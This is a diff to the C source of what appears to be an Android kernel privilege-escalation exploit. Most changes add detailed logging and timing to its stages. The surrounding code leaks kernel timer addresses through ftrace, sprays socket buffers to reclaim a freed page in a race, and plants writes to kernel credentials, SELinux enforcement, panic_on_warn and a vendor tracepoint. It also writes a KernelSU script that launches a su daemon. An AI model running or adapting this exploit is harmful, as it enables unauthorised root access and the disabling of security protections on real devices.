@@ -92,6 +92,7 @@
 #include <sys/prctl.h>
 #include <sys/resource.h>
 #include <sys/stat.h>
+#include <sys/utsname.h>
 
 #define TR "/sys/kernel/tracing"
 #define ROOTD_PATH "/data/local/tmp/rootd.sock"
@@ -140,6 +141,8 @@ struct timer_cfg
     char ksu_kmi[64];                      /* KernelSU late-load --kmi */
 };
 static struct timer_cfg g_cfg;
+static _Atomic unsigned long long g_log_sequence;
+static void logf(const char *fmt, ...);
 
 static void parse_conf_line(char *line)
 {
@@ -180,7 +183,15 @@ static void parse_conf_line(char *line)
         return;
     }
 
-    num = strtoull(val, NULL, 0);
+    {
+        char *end = NULL;
+
+        errno = 0;
+        num = strtoull(val, &end, 0);
+        if (errno || end == val || (end && *end))
+            logf("[conf] invalid numeric value key=%s value=%s errno=%d\n",
+                 key, val, errno);
+    }
     if (!strcmp(key, "timer_site")) g_cfg.timer_site = num;
     else if (!strcmp(key, "timer_alloc")) g_cfg.timer_alloc = num;
     else if (!strcmp(key, "cred_req")) g_cfg.cred_req = num;
@@ -200,6 +211,7 @@ static void parse_conf_line(char *line)
     else if (!strcmp(key, "selinux_sid_kernel")) g_cfg.selinux_sid_kernel = num;
     else if (!strcmp(key, "sys_exit_tp")) g_cfg.sys_exit_tp = num;
     else if (!strcmp(key, "vivo_disarm")) g_cfg.vivo_disarm = num;
+    else logf("[conf] ignored key=%s value=%s\n", key, val);
 }
 
 static int load_conf(const char *path)
@@ -209,17 +221,40 @@ static int load_conf(const char *path)
 
     if (!f)
     {
-        fprintf(stderr, "[-] cannot open conf: %s\n", path);
+        logf("[-] cannot open conf path=%s errno=%d (%s)\n", path, errno,
+             strerror(errno));
         return -1;
     }
-    while (fgets(line, sizeof(line), f))
-        parse_conf_line(line);
-    fclose(f);
+    {
+        unsigned line_no = 0;
+
+        logf("[conf] open path=%s\n", path);
+        while (fgets(line, sizeof(line), f))
+        {
+            size_t len = strcspn(line, "\r\n");
+
+            line[len] = '\0';
+            line_no++;
+            logf("[conf] line=%u text=%s\n", line_no, line);
+            parse_conf_line(line);
+        }
+        if (ferror(f))
+            logf("[conf] read failed path=%s errno=%d (%s)\n", path, errno,
+                 strerror(errno));
+        logf("[conf] read complete path=%s lines=%u\n", path, line_no);
+    }
+    if (fclose(f) != 0)
+        logf("[conf] close failed path=%s errno=%d (%s)\n", path, errno,
+             strerror(errno));
 
     if (!g_cfg.selinux_state || !g_cfg.task_cred_off ||
         !g_cfg.copy_process_low21 || !g_cfg.task_alloc_bytes || !g_cfg.ksu_kmi[0])
     {
-        fprintf(stderr, "[-] conf missing required fields\n");
+        logf("[-] conf missing required fields selinux_state=%d task_cred_off=%d "
+             "copy_process_low21=%d task_alloc_bytes=%d ksu_kmi=%d\n",
+             !!g_cfg.selinux_state, !!g_cfg.task_cred_off,
+             !!g_cfg.copy_process_low21, !!g_cfg.task_alloc_bytes,
+             !!g_cfg.ksu_kmi[0]);
         return -1;
     }
     /*
@@ -231,11 +266,24 @@ static int load_conf(const char *path)
      */
     if (!g_cfg.timer_alloc)
     {
-        fprintf(stderr, "[-] conf needs timer_alloc (used to identify the allocation)\n");
+        logf("[-] conf needs timer_alloc (used to identify the allocation)\n");
         return -1;
     }
     if (!g_cfg.timer_site)
-        fprintf(stderr, "[!] no timer_site in conf; falling back to size+base calibration\n");
+        logf("[!] no timer_site in conf; falling back to size+base calibration\n");
+    logf("[conf] values timer_site=%#llx timer_alloc=%#llx cred_req=%#llx "
+         "cred_alloc=%#llx cred_uid_off=%#llx selinux_state=%#llx "
+         "panic_on_warn=%#llx task_cred_off=%#llx copy_process_low21=%#llx "
+         "task_alloc_bytes=%#llx fullcap=%#llx root_user=%#llx "
+         "init_user_ns=%#llx init_ucounts=%#llx init_groups=%#llx "
+         "selinux_blob_off=%#llx selinux_sid_kernel=%#llx sys_exit_tp=%#llx "
+         "vivo_disarm=%#llx ksu_kmi=%s\n",
+         g_cfg.timer_site, g_cfg.timer_alloc, g_cfg.cred_req, g_cfg.cred_alloc,
+         g_cfg.cred_uid_off, g_cfg.selinux_state, g_cfg.panic_on_warn,
+         g_cfg.task_cred_off, g_cfg.copy_process_low21, g_cfg.task_alloc_bytes,
+         g_cfg.fullcap, g_cfg.root_user, g_cfg.init_user_ns, g_cfg.init_ucounts,
+         g_cfg.init_groups, g_cfg.selinux_blob_off, g_cfg.selinux_sid_kernel,
+         g_cfg.sys_exit_tp, g_cfg.vivo_disarm, g_cfg.ksu_kmi);
     return 0;
 }
 
@@ -251,11 +299,25 @@ static int vivo_disarm_enabled(void)
     const char *e = getenv("TIMER_VIVO");
 
     if (e && !strcmp(e, "0"))
+    {
+        logf("[vivo] disarm=skip reason=TIMER_VIVO=0\n");
         return 0;
+    }
     if (!g_cfg.vivo_disarm || !g_cfg.sys_exit_tp)
+    {
+        logf("[vivo] disarm=skip reason=conf_gate vivo_disarm=%#llx "
+             "sys_exit_tp=%#llx\n", g_cfg.vivo_disarm, g_cfg.sys_exit_tp);
         return 0;
+    }
     if ((g_cfg.sys_exit_tp & 7) || g_cfg.sys_exit_tp < 0xffffff8000000000ULL)
+    {
+        logf("[vivo] disarm=skip reason=invalid_tracepoint address=%#llx\n",
+             g_cfg.sys_exit_tp);
         return 0;
+    }
+    logf("[vivo] disarm=enabled source=%s address=%#llx\n",
+         e && !strcmp(e, "1") ? "TIMER_VIVO=1" : "conf",
+         g_cfg.sys_exit_tp);
     return 1;
 }
 
@@ -289,15 +351,17 @@ static int g_fake_stage;
 static unsigned long long g_child_task;
 static unsigned g_t_page_alloc, g_t_page_free;
 
-static void logf(const char *fmt, ...);
-
 static void slab_usage(const char *tag)
 {
     FILE *f = fopen("/proc/slabinfo", "r");
     char line[256];
 
     if (!f)
+    {
+        logf("[slab] open /proc/slabinfo failed tag=%s errno=%d (%s)\n", tag,
+             errno, strerror(errno));
         return;
+    }
     while (fgets(line, sizeof(line), f))
     {
         unsigned active = 0, total = 0;
@@ -313,29 +377,118 @@ static void slab_usage(const char *tag)
 
 static void logf(const char *fmt, ...)
 {
+    struct timespec ts;
+    unsigned long long ms;
+    unsigned long long seq;
+    long tid;
+    char line[16384];
+    int prefix, body;
+    size_t len, off = 0;
     va_list ap;
 
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    ms = (unsigned long long)ts.tv_sec * 1000ULL +
+         (unsigned long long)ts.tv_nsec / 1000000ULL;
+    tid = (long)syscall(SYS_gettid);
+    seq = atomic_fetch_add(&g_log_sequence, 1) + 1;
+    prefix = snprintf(line, sizeof(line),
+                      "[mono=%llu.%03llu #%06llu pid=%d tid=%ld] ",
+                      ms / 1000ULL, ms % 1000ULL, seq, getpid(), tid);
+    if (prefix < 0 || (size_t)prefix >= sizeof(line))
+        return;
     va_start(ap, fmt);
-    vprintf(fmt, ap);
+    body = vsnprintf(line + prefix, sizeof(line) - (size_t)prefix, fmt, ap);
     va_end(ap);
+    if (body < 0)
+        return;
+    len = (size_t)prefix + (size_t)body;
+    if (len >= sizeof(line))
+    {
+        static const char truncated[] = " [log message truncated]\n";
+        size_t suffix = sizeof(truncated) - 1;
+
+        len = sizeof(line) - 1;
+        memcpy(line + len - suffix, truncated, suffix);
+    }
+    while (off < len)
+    {
+        ssize_t n = write(STDOUT_FILENO, line + off, len - off);
+
+        if (n < 0 && errno == EINTR)
+            continue;
+        if (n <= 0)
+            break;
+        off += (size_t)n;
+    }
     (void)fsync(STDOUT_FILENO);
 }
 
 static int wr(const char *p, const char *s)
 {
+    size_t requested = strlen(s);
     int fd = open(p, O_WRONLY);
+
     if (fd < 0)
+    {
+        int e = errno;
+
+        logf("[io] op=open-write path=%s result=fail errno=%d (%s)\n", p, e,
+             strerror(e));
         return -1;
-    int r = write(fd, s, strlen(s));
-    close(fd);
+    }
+    ssize_t r = write(fd, s, requested);
+    int write_errno = r < 0 ? errno : 0;
+    int close_rc = close(fd);
+    int close_errno = close_rc < 0 ? errno : 0;
+
+    logf("[io] op=write path=%s value=%s requested=%zu written=%zd "
+         "write_errno=%d close_rc=%d close_errno=%d result=%s\n",
+         p, s, requested, r, write_errno, close_rc, close_errno,
+         r < 0 ? "fail" : (size_t)r == requested ? "complete" : "short");
     return r < 0 ? -1 : 0;
 }
-static void pin(int cpu)
+
+static void log_runtime_env(const char *name)
+{
+    const char *value = getenv(name);
+
+    logf("[env] %s=%s\n", name, value ? value : "<unset>");
+}
+
+static void log_runtime_context(int argc, char **argv)
+{
+    static const char *const env_names[] = {
+        "TIMER_VIVO", "DUAL_CRED", "SKIP_SELINUX", "SKIP_PANIC_STAGE",
+        "KEEP_STAGE", "PRE_CG", "CAPS_ONLY", "SKIP_FAKE", "CRED_INPLACE",
+        "ZERO_MODDIS", "PROBE_CRED_ZERO", "PROBE_OFF_ZERO", "FAKE_OFF",
+        "AW_OFF", "SURVIVE_PROBE", "GATE_FILE", "EXECFAIL", "CRASH_TRIGGER",
+        "CRASH_DELAY_US", "CRASH_LOG", "EXEC_SPIN", "LOCKERS", "KILLER",
+        "PAD_FDS", "LEADER_MPROTECT", "VMA_COUNT", "DUMP_KMEM",
+        "TASK_SCAN_DEBUG", "PCP_PRIME_PAGES", "BURST_WAIT_MS",
+        "SKIP_CHILD_STATE", "TEST_INIT_MODULE", "RMMOD", "LOAD_KO",
+        "READ_MODTEXT", "CHILD_EXIT_AT_WAKE"
+    };
+    struct utsname uts;
+
+    logf("[run] start argc=%d uid=%d euid=%d gid=%d egid=%d pid=%d ppid=%d "
+         "binary=%s\n", argc, (int)getuid(), (int)geteuid(), (int)getgid(),
+         (int)getegid(), getpid(), getppid(), argv[0] ? argv[0] : "<null>");
+    for (int i = 0; i < argc; i++)
+        logf("[run] argv[%d]=%s\n", i, argv[i] ? argv[i] : "<null>");
+    if (uname(&uts) == 0)
+        logf("[run] kernel=%s nodename=%s machine=%s\n", uts.release,
+             uts.nodename, uts.machine);
+    else
+        logf("[run] uname failed errno=%d (%s)\n", errno, strerror(errno));
+    for (size_t i = 0; i < sizeof(env_names) / sizeof(env_names[0]); i++)
+        log_runtime_env(env_names[i]);
+}
+static int pin(int cpu)
 {
     cpu_set_t set;
     CPU_ZERO(&set);
     CPU_SET(cpu, &set);
-    sched_setaffinity(0, sizeof(set), &set);
+    return sched_setaffinity(0, sizeof(set), &set);
 }
 static unsigned u32(const unsigned char *b, size_t o)
 {
@@ -727,7 +880,11 @@ static int discover_page_types(unsigned char *raw)
     m = mmap(NULL, len, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS,
              -1, 0);
     if (m == MAP_FAILED)
+    {
+        logf("[phase] page_type_discovery mmap_failed bytes=%zu errno=%d (%s)\n",
+             len, errno, strerror(errno));
         return -1;
+    }
     /*
      * Force 4 KiB pages: with THP=always the whole range becomes a couple of
      * order-9 allocations, the histogram then holds two records instead of
@@ -762,6 +919,8 @@ static int discover_page_types(unsigned char *raw)
 
     log_hist("alloc-phase", h1, n1, r1);
     log_hist("free-phase", h2, n2, r2);
+    logf("[phase] page_type_discovery observed alloc_kinds=%d alloc_records=%ld "
+         "free_kinds=%d free_records=%ld\n", n1, r1, n2, r2);
 
     g_t_page_alloc = hist_best(h1, n1, 16, 0);
     if (!g_t_page_alloc)
@@ -773,6 +932,8 @@ static int discover_page_types(unsigned char *raw)
     if (!g_t_page_free)
         logf("[!] no distinct free type; spray phases will run together\n");
     logf("[ids] page_alloc=%u page_free=%u\n", g_t_page_alloc, g_t_page_free);
+    logf("[phase] page_type_discovery end result=ok alloc_id=%u free_id=%u\n",
+         g_t_page_alloc, g_t_page_free);
     return 0;
 }
 
@@ -895,7 +1056,11 @@ static unsigned long long calibrate_base(unsigned char *raw)
     trace_stop();
     n = read_cpu(g_cpu, raw, 32u << 20);
     if (n <= 0)
+    {
+        logf("[phase] base_calibration trace_read=%ld cpu=%d errno=%d (%s)\n",
+             n, g_cpu, errno, strerror(errno));
         return 0;
+    }
 
     {
         int c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, NULL);
@@ -947,6 +1112,9 @@ static unsigned long long calibrate_base(unsigned char *raw)
                 best = hist[k];
             }
         logf("[base] made=%d best=%#llx count=%llu\n", made, best, bestc);
+        logf("[phase] base_calibration end result=%s trace_bytes=%ld "
+             "timers_created=%d candidates=%d votes=%llu\n",
+             bestc >= 4 ? "ok" : "insufficient_votes", n, made, hc, bestc);
         return bestc >= 4 ? best : 0;
     }
 }
@@ -958,10 +1126,17 @@ static void kick_rss(void)
                    MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
 
     if (p == MAP_FAILED)
+    {
+        logf("[memory] kick_rss mmap failed bytes=%zu errno=%d (%s)\n", n,
+             errno, strerror(errno));
         return;
+    }
     for (size_t i = 0; i < n; i += PAGE)
         p[i] = 1;
-    munmap(p, n);
+    if (munmap(p, n) != 0)
+        logf("[memory] kick_rss munmap failed bytes=%zu errno=%d (%s)\n", n,
+             errno, strerror(errno));
+    logf("[memory] kick_rss complete bytes=%zu pages=%zu\n", n, n / PAGE);
 }
 
 static timer_t *g_prefill;
@@ -972,14 +1147,28 @@ static void prefill_timers(int n)
 
     g_prefill = calloc((size_t)n, sizeof(*g_prefill));
     if (!g_prefill)
+    {
+        logf("[timer] prefill allocation failed count=%d errno=%d (%s)\n", n,
+             errno, strerror(errno));
         return;
+    }
     memset(&ev, 0, sizeof(ev));
     ev.sigev_notify = SIGEV_NONE;
+    int created = 0;
+    int saved_errno = 0;
+
     for (int i = 0; i < n; i++)
     {
         if (timer_create(CLOCK_MONOTONIC, &ev, &g_prefill[i]))
+        {
+            saved_errno = errno;
             break;
+        }
+        created++;
     }
+    logf("[timer] prefill requested=%d created=%d errno=%d%s%s%s\n", n,
+         created, saved_errno, saved_errno ? " (" : "",
+         saved_errno ? strerror(saved_errno) : "", saved_errno ? ")" : "");
 }
 
 static int prepare_fragmented_range(void)
@@ -1484,7 +1673,8 @@ static int rootd_client(const char *cmd)
     fd = socket(AF_UNIX, SOCK_STREAM, 0);
     if (fd < 0)
     {
-        fprintf(stderr, "rootd: socket: %s\n", strerror(errno));
+        logf("[rootd-client] socket failed errno=%d (%s)\n", errno,
+             strerror(errno));
         return 2;
     }
     memset(&sa, 0, sizeof(sa));
@@ -1492,7 +1682,8 @@ static int rootd_client(const char *cmd)
     strncpy(sa.sun_path, ROOTD_PATH, sizeof(sa.sun_path) - 1);
     if (connect(fd, (struct sockaddr *)&sa, sizeof(sa)) < 0)
     {
-        fprintf(stderr, "rootd: connect %s: %s\n", ROOTD_PATH, strerror(errno));
+        logf("[rootd-client] connect path=%s failed errno=%d (%s)\n",
+             ROOTD_PATH, errno, strerror(errno));
         close(fd);
         return 2;
     }
@@ -1536,7 +1727,11 @@ static void write_ksu_script(void)
     FILE *f = fopen(path, "w");
 
     if (!f)
+    {
+        logf("[ksu-script] create path=%s failed errno=%d (%s)\n", path,
+             errno, strerror(errno));
         return;
+    }
     fputs("#!/system/bin/sh\n", f);
     fputs("[ -x /data/local/tmp/sud/sud ] && /data/local/tmp/sud/sud --daemon --replace\n", f);
     fputs("echo \"[ksu] start uid=$(id -u) selinux=$(getenforce)\"\n", f);
@@ -1654,8 +1849,18 @@ static void write_ksu_script(void)
           " dmesg 2>/dev/null | tail -15; fi\n", f);
     fputs("true\n", f);
     fputs("echo \"[ksu] enforce=$(getenforce)\"\n", f);
-    fclose(f);
-    (void)chmod(path, 0755);
+    long bytes = ftell(f);
+    int flush_rc = fflush(f);
+    int flush_errno = flush_rc < 0 ? errno : 0;
+    int close_rc = fclose(f);
+    int close_errno = close_rc < 0 ? errno : 0;
+    int chmod_rc = chmod(path, 0755);
+    int chmod_errno = chmod_rc < 0 ? errno : 0;
+
+    logf("[ksu-script] write path=%s bytes=%ld flush_rc=%d flush_errno=%d "
+         "close_rc=%d close_errno=%d chmod_rc=%d chmod_errno=%d\n",
+         path, bytes, flush_rc, flush_errno, close_rc, close_errno, chmod_rc,
+         chmod_errno);
 }
 
 static int selinux_enforcing(void)
@@ -1666,10 +1871,19 @@ static int selinux_enforcing(void)
     if (f)
     {
         if (fscanf(f, "%d", &v) != 1)
+        {
+            logf("[verify] read /sys/fs/selinux/enforce parse_failed errno=%d (%s)\n",
+                 errno, strerror(errno));
             v = -1;
-        fclose(f);
+        }
+        if (fclose(f) != 0)
+            logf("[verify] close /sys/fs/selinux/enforce failed errno=%d (%s)\n",
+                 errno, strerror(errno));
     }
-    logf("[ksu] selinux enforce=%d\n", v);
+    else
+        logf("[verify] open /sys/fs/selinux/enforce failed errno=%d (%s)\n",
+             errno, strerror(errno));
+    logf("[verify] readback name=selinux.enforce value=%d\n", v);
     return v;
 }
 
@@ -1681,9 +1895,18 @@ static int read_panic_on_warn(void)
     if (f)
     {
         if (fscanf(f, "%d", &value) != 1)
+        {
+            logf("[verify] read /proc/sys/kernel/panic_on_warn parse_failed "
+                 "errno=%d (%s)\n", errno, strerror(errno));
             value = -1;
-        fclose(f);
+        }
+        if (fclose(f) != 0)
+            logf("[verify] close /proc/sys/kernel/panic_on_warn failed "
+                 "errno=%d (%s)\n", errno, strerror(errno));
     }
+    else
+        logf("[verify] open /proc/sys/kernel/panic_on_warn failed errno=%d (%s)\n",
+             errno, strerror(errno));
     /*
      * -1 = 读不到。父进程在 shell 域时 /proc/sys/kernel/panic_on_warn 是
      * root-only，必然读不到；这不代表值异常，只是没法先验。真正能证明
@@ -1713,10 +1936,24 @@ static void run_plant(unsigned long long target, int tag, int mode,
                       struct plant_res *res, unsigned char *raw)
 {
     long t0 = now_ms();
+
+    logf("[plant] begin tag=%d mode=%d target=%#llx\n", tag, mode, target);
     run_plant_impl(target, tag, mode, res, raw);
-    logf("[timing] run_plant tag=%d mode=%d elapsed_s=%.3fs ok=%d retry=%d\n",
+    logf("[plant] end tag=%d mode=%d elapsed_s=%.3fs plant_hit=%d retryable=%d "
+         "target_readback=not_performed\n",
          tag, mode, (now_ms() - t0) / 1000.0,
          res ? res->ok : 0, res ? res->retry : 0);
+}
+
+static const char *plant_mode_name(int mode)
+{
+    switch (mode)
+    {
+    case 2: return "fake";
+    case 3: return "slide-probe";
+    case 4: return "arbitrary-write";
+    default: return "zero";
+    }
 }
 
 static int stage_write(unsigned long long target, int mode,
@@ -1728,29 +1965,34 @@ static int stage_write(unsigned long long target, int mode,
     for (int attempt = 1; attempt <= 3; attempt++)
     {
         memset(&r, 0, sizeof(r));
-        logf("[+] stage %s target=%#llx mode=%s attempt=%d\n", what, target,
-             mode == 2 ? "fake" : "zero", attempt);
+        logf("[stage] begin name=%s target=%#llx mode=%s attempt=%d/3\n",
+             what, target, plant_mode_name(mode), attempt);
         run_plant(target, 1, mode, &r, raw);
+        logf("[stage] plant_result name=%s attempt=%d plant_hit=%d retryable=%d "
+             "target_readback=not_performed\n", what, attempt, r.ok, r.retry);
         if (r.ok)
         {
             if (out)
                 *out = r;
+            logf("[stage] end name=%s result=plant_hit target_effect=unverified "
+                 "attempt=%d\n", what, attempt);
             return 0;
         }
         if (!r.retry)
         {
-            logf("[-] stage %s failed\n", what);
+            logf("[-] stage end name=%s result=failed retryable=0 attempt=%d\n",
+                 what, attempt);
             return -1;
         }
     }
-    logf("[-] stage %s exhausted retries\n", what);
+    logf("[-] stage end name=%s result=retries_exhausted attempts=3\n", what);
     return -1;
 }
 
 #define SPRAY_THREADS 8
 #define SPRAY_SOCKS 2048
-#define SPRAY_PRE 8000
-#define SPRAY_POST 40000
+#define SPRAY_PRE 2000
+#define SPRAY_POST 8000
 static _Atomic int g_burst, g_burst2, g_stop_spray;
 static int g_pool[SPRAY_SOCKS][2];
 static int g_pool_n;
@@ -1766,15 +2008,35 @@ struct spray_arg
 static void ensure_pool(void)
 {
     int snd = 16 << 20;
+    int setopt_failures = 0;
+    int first_setopt_errno = 0;
 
     if (g_pool_n)
+    {
+        logf("[resource] spray_pool reuse sockets=%d\n", g_pool_n);
         return;
+    }
     for (int i = 0; i < SPRAY_SOCKS; i++)
     {
+        errno = 0;
         if (socketpair(AF_UNIX, SOCK_STREAM, 0, g_pool[i]))
+        {
+            logf("[resource] socketpair stop index=%d errno=%d (%s) created=%d\n",
+                 i, errno, strerror(errno), g_pool_n);
             break;
-        setsockopt(g_pool[i][0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
-        setsockopt(g_pool[i][1], SOL_SOCKET, SO_RCVBUF, &snd, sizeof(snd));
+        }
+        if (setsockopt(g_pool[i][0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd)))
+        {
+            setopt_failures++;
+            if (!first_setopt_errno)
+                first_setopt_errno = errno;
+        }
+        if (setsockopt(g_pool[i][1], SOL_SOCKET, SO_RCVBUF, &snd, sizeof(snd)))
+        {
+            setopt_failures++;
+            if (!first_setopt_errno)
+                first_setopt_errno = errno;
+        }
         g_pool_n++;
     }
     /*
@@ -1785,7 +2047,9 @@ static void ensure_pool(void)
      */
     if (g_pool_n < SPRAY_THREADS * 2)
         park_forever("too few spray sockets (RLIMIT_NOFILE?)");
-    logf("[+] spray pool=%d sockets\n", g_pool_n);
+    logf("[resource] spray_pool created_pairs=%d sockets=%d requested_pairs=%d "
+         "setsockopt_failures=%d first_errno=%d\n", g_pool_n, g_pool_n * 2,
+         SPRAY_SOCKS, setopt_failures, first_setopt_errno);
 }
 
 static void ensure_raw(void)
@@ -1797,7 +2061,14 @@ static void ensure_raw(void)
         if (g_rawfd[cpu] >= 0)
             continue;
         snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
+        errno = 0;
         g_rawfd[cpu] = open(path, O_RDONLY | O_NONBLOCK);
+        if (g_rawfd[cpu] < 0)
+            logf("[trace] open cpu=%d path=%s failed errno=%d (%s)\n", cpu,
+                 path, errno, strerror(errno));
+        else
+            logf("[trace] open cpu=%d path=%s fd=%d\n", cpu, path,
+                 g_rawfd[cpu]);
     }
 }
 
@@ -1968,6 +2239,8 @@ static void *spray_thread(void *x)
 static void run_plant_impl(unsigned long long target, int tag, int mode,
                            struct plant_res *res, unsigned char *raw)
 {
+    long stage_t0 = now_ms();
+    long capture_t0;
     unsigned long long ptrs[NTIMERS];
     unsigned long long pfn = 0, slab_pfn = 0;
     unsigned char *payload = NULL;
@@ -2018,6 +2291,7 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
     int etid = 0;
     if (read(tid_p[0], &etid, sizeof(etid)) != sizeof(etid))
         logf("[-] exec tid not received\n");
+    capture_t0 = now_ms();
 
     /*
      * The exec thread is paused after creating its 4096 timers.  Capture V,
@@ -2033,6 +2307,8 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
     nrec = n > 0 ? scan_timer_allocs(raw, (size_t)n, etid, ptrs, NTIMERS,
                                      &site0)
                  : 0;
+    logf("[timing] plant%d capture_read_scan_ms=%ld bytes=%ld recs=%d\n",
+         tag, now_ms() - capture_t0, n, nrec);
     if (!nrec || !site0)
     {
         trace_stop();
@@ -2044,10 +2320,18 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
     {
         int ns = 0, np = 0;
         unsigned long long base;
+        const char *base_source = "cached";
 
-        base = plant_base(raw, (size_t)n, etid, ptrs, nrec, &ns, &np);
+        /* The kernel linear-map base is stable for this process/boot.  main()
+         * already calibrated it once; re-voting on every plant scans the same
+         * trace buffer again without adding new information.  Keep the old
+         * vote path as a fallback for callers without a startup calibration. */
+        base = g_base;
         if (!base)
-            base = g_base;
+        {
+            base_source = "plant_vote";
+            base = plant_base(raw, (size_t)n, etid, ptrs, nrec, &ns, &np);
+        }
         if (!base || base < 0xffffff0000000000ULL ||
             base > 0xfffffffffffff000ULL)
         {
@@ -2071,8 +2355,10 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
         for (int i = 0; i < nrec; i++)
             if (ptrs[i] >= base && ptrs[i] < 0xfffffffffffff000ULL)
                 kept[nkeep++] = ptrs[i];
-        logf("[+] plant%d base=%#llx slabs=%d pfns=%d recs=%d kept=%d\n",
-             tag, base, ns, np, nrec, nkeep);
+        logf("[+] plant%d base=%#llx source=%s slabs=%d pfns=%d recs=%d kept=%d\n",
+             tag, base, base_source, ns, np, nrec, nkeep);
+        logf("[timing] plant%d base_resolve_ms=%ld source=%s\n", tag,
+             now_ms() - capture_t0, base_source);
     }
     if (nkeep <= VICTIM_IDX)
     {
@@ -2331,6 +2617,8 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
      * 只动 pcp 张力，不改 payload/时序语义；失败就当没做。
      */
     prime_order0_pcp();
+    logf("[timing] plant%d pre_race_setup_ms=%ld\n", tag,
+         now_ms() - stage_t0);
     {
         int per = g_pool_n / SPRAY_THREADS;
 
@@ -2368,6 +2656,7 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
     }
 
     siginfo_t si;
+    long zombie_wait_t0 = now_ms();
     if (wait_zombie(T, &si))
     {
         atomic_store(&g_stop_spray, 1);
@@ -2379,6 +2668,8 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
         g_held++;
         return;
     }
+    logf("[timing] plant%d zombie_wait_ms=%ld\n", tag,
+         now_ms() - zombie_wait_t0);
     logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
          tag, T, etid, si.si_code, si.si_status);
     if (si.si_code != CLD_KILLED)
@@ -2418,8 +2709,10 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
      * otherwise leave the page to the next caller.
      */
     long t1 = now_ms();
-    int hit = 0, stolen = 0;
+    long deadline_ms;
+    int hit = 0, stolen = 0, stolen_grace_started = 0;
     int wait_ms = 3000;
+    int stolen_grace_ms = 150;
     {
         const char *w = getenv("BURST_WAIT_MS");
 
@@ -2427,9 +2720,17 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
             wait_ms = atoi(w);
         if (wait_ms < 200)
             wait_ms = 200;
+        w = getenv("BURST_STOLEN_GRACE_MS");
+        if (w)
+            stolen_grace_ms = atoi(w);
+        if (stolen_grace_ms < 0)
+            stolen_grace_ms = 0;
+        if (stolen_grace_ms > wait_ms)
+            stolen_grace_ms = wait_ms;
     }
+    deadline_ms = t1 + wait_ms;
 
-    while (!hit && now_ms() - t1 < wait_ms)
+    while (!hit && now_ms() < deadline_ms)
     {
         for (int cpu = 0; cpu < 8 && !hit; cpu++)
         {
@@ -2452,13 +2753,36 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
                 atomic_store(&g_burst2, 1);
             }
         }
+        /*
+         * Once the freed victim PFN is positively observed in another task's
+         * allocation, a three-second wait rarely changes the outcome. Keep a
+         * short grace window so a rapid free/reallocation by our spray can
+         * still hit, then finish this attempt and move to the next victim.
+         * This is evidence-based: no shorter deadline is applied to an
+         * unconfirmed trace miss, where a dropped/delayed record is possible.
+         */
+        long now = now_ms();
+        if (stolen && free_seen && !stolen_grace_started)
+        {
+            long stolen_deadline = now + stolen_grace_ms;
+
+            if (deadline_ms > stolen_deadline)
+                deadline_ms = stolen_deadline;
+            stolen_grace_started = 1;
+            logf("[timing] plant%d stolen-page grace=%dms pid=%d; "
+                 "shortening remaining wait to %ldms\n", tag,
+                 stolen_grace_ms, stolen, deadline_ms - now);
+        }
         if (!hit)
             usleep(50);
     }
     atomic_store(&g_stop_spray, 1);
     atomic_store(&g_burst2, 1);
+    long spray_join_t0 = now_ms();
     for (int i = 0; i < SPRAY_THREADS; i++)
         pthread_join(th[i], NULL);
+    logf("[timing] plant%d spray_join_ms=%ld\n", tag,
+         now_ms() - spray_join_t0);
     trace_stop();
     for (int cpu = 0; cpu < 8 && !hit; cpu++)
     {
@@ -2498,11 +2822,15 @@ static void run_plant_impl(unsigned long long target, int tag, int mode,
     usleep(1000);
     int st = 0;
     waitpid(T, &st, 0);
-    logf("[+] plant%d reaped status=%#x\n", tag, st);
+    logf("[plant] child_reaped tag=%d pid=%d wait_status=%#x exited=%d "
+         "exit_code=%d signaled=%d signal=%d\n", tag, T, st,
+         WIFEXITED(st), WIFEXITED(st) ? WEXITSTATUS(st) : -1,
+         WIFSIGNALED(st), WIFSIGNALED(st) ? WTERMSIG(st) : 0);
     res->A = fake_A ? fake_A : V + 0x78;
     res->ok = 1;
-    logf("[+] plant%d write mode=%s target=%#llx\n", tag,
-         mode == 2 ? "fake" : "zero", target);
+    logf("[plant] reclaimed_page_hit tag=%d mode=%s target=%#llx "
+         "candidate_value=%#llx target_readback=not_performed\n", tag,
+         plant_mode_name(mode), target, res->A);
     free(payload);
 }
 
@@ -3231,10 +3559,20 @@ static void bump_trace_buffer(void)
 
     if (fd >= 0)
     {
-        if (read(fd, b, sizeof(b) - 1) > 0)
+        ssize_t n = read(fd, b, sizeof(b) - 1);
+
+        if (n > 0)
             cur = atoi(b);
-        close(fd);
+        else
+            logf("[trace] read buffer_size_kb bytes=%zd errno=%d (%s)\n", n,
+                 errno, strerror(errno));
+        if (close(fd) != 0)
+            logf("[trace] close buffer_size_kb failed errno=%d (%s)\n", errno,
+                 strerror(errno));
     }
+    else
+        logf("[trace] open buffer_size_kb failed errno=%d (%s)\n", errno,
+             strerror(errno));
     if (cur > 0 && cur < 8192)
     {
         char v[16];
@@ -3244,7 +3582,7 @@ static void bump_trace_buffer(void)
         logf("[+] buffer_size_kb %d -> 8192 (best effort)\n", cur);
         return;
     }
-    logf("[+] buffer_size_kb=%d\n", cur);
+    logf("[trace] buffer_size_kb observed=%d\n", cur);
 }
 
 /*
@@ -3337,7 +3675,12 @@ int main(int argc, char **argv)
 
     /* child re-exec with "wait": block and report, no conf needed */
     if (argc > 1 && !strcmp(argv[1], "wait"))
+    {
+        logf("[run] entry=wait pid=%d ppid=%d mode=%s\n", getpid(), getppid(),
+             argc > 2 ? argv[2] : "verify");
+        log_runtime_context(argc, argv);
         return wait_child_main(argc > 2 ? argv[2] : "verify");
